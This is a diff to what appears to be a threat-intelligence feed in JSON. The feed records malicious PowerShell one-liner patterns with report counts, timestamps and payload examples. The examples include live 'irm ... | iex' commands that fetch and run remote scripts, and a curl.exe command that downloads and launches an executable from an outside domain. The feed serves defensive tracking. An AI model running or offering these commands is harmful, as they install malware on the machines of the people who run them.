@@ -1,10 +1,10 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 17,
-    "ReportCount": 17,
+    "DistinctPayloadCount": 20,
+    "ReportCount": 20,
     "FirstSeen": "2026-12-01T14:37:03.335000+00:00",
-    "LastSeen": "2026-12-08T05:53:55.712000+00:00",
+    "LastSeen": "2026-12-08T11:53:39.067000+00:00",
     "ReportIds": [
       "cmx4sw78x019d0omlc5gfwn1x",
       "cmx5olom209ym0oml58cxaomx",
@@ -22,7 +22,10 @@
       "cmxe1jqnt03uw0omlmos7cwtj",
       "cmxe8guei04kd0oml720a2dy8",
       "cmxe9uppp04ri0omlyleu2x12",
-      "cmxeaaf2704vl0omle8vmmyl3"
+      "cmxeaaf2704vl0omle8vmmyl3",
+      "cmxen40hy06130omlmy5cqda7",
+      "cmxen4qfm062c0omlavh0oc7x",
+      "cmxen50zp062w0oml5yxt1uae"
     ],
     "PayloadExamples": [
       "irm 'browse-gh-codes.beer/0d6ec48693e31c4b'|iex;",
@@ -40,7 +43,10 @@
       "irm 'browse-gh-codes.beer/f65e7695e1be90ed'|iex;",
       "irm 'cloflare-codes.beer/2907132a4c3911dc'|iex;",
       "irm 'cloflare-codes.beer/45e1e4b6b1d17806'|iex;",
+      "irm 'cloflare-codes.beer/5024b3d8be0f2098'|iex;",
+      "irm 'cloflare-codes.beer/52fc2a4064b2f034'|iex;",
       "irm 'cloflare-codes.beer/703c1d858e4332b1'|iex;",
+      "irm 'cloflare-codes.beer/7c4d0d65250f582b'|iex;",
       "irm 'codes-veri.beer/9d9852bdb5585567'|iex;"
     ]
   },
@@ -445,9 +451,9 @@
   {
     "Pattern": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"<URL>\"; if (Test-Path $p) { Start-Process $p }; exit",
     "DistinctPayloadCount": 1,
-    "ReportCount": 7,
+    "ReportCount": 8,
     "FirstSeen": "2026-12-02T10:04:29.026000+00:00",
-    "LastSeen": "2026-12-08T00:12:45.427000+00:00",
+    "LastSeen": "2026-12-08T11:53:11.114000+00:00",
     "ReportIds": [
       "cmx5ylitv0aky0oml56q440ks",
       "cmx6z7bhr0dnl0oml6ifg6cl5",
@@ -455,7 +461,8 @@
       "cmx7oxco30ejq0omle7mq08wh",
       "cmxderbqu005n0omlg59fptiz",
       "cmxdfuu0300mc0oml3kxet0or",
-      "cmxdy3o2w02x90omloz5wh78m"
+      "cmxdy3o2w02x90omloz5wh78m",
+      "cmxen4fay061s0omlvhtmoqhg"
     ],
     "PayloadExamples": [
       "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit"
@@ -464,14 +471,15 @@
   {
     "Pattern": "IRM <URL>\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX",
     "DistinctPayloadCount": 1,
-    "ReportCount": 4,
+    "ReportCount": 5,
     "FirstSeen": "2026-12-07T15:30:02.927000+00:00",
-    "LastSeen": "2026-12-08T05:06:14.445000+00:00",
+    "LastSeen": "2026-12-08T11:52:14.857000+00:00",
     "ReportIds": [
       "cmxdffgmq000i0omlp1sv54q7",
       "cmxdfhkjb005c0omlmfua0gf4",
       "cmxdx2ski02ie0omluncu71qs",
-      "cmxe8l3ae04mo0omlo57ujy5f"
+      "cmxe8l3ae04mo0omlo57ujy5f",
+      "cmxen37xz06030omlgy2cl2ck"
     ],
     "PayloadExamples": [
       "IRM fastly[.]jsdelivr[.]net/g\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX"
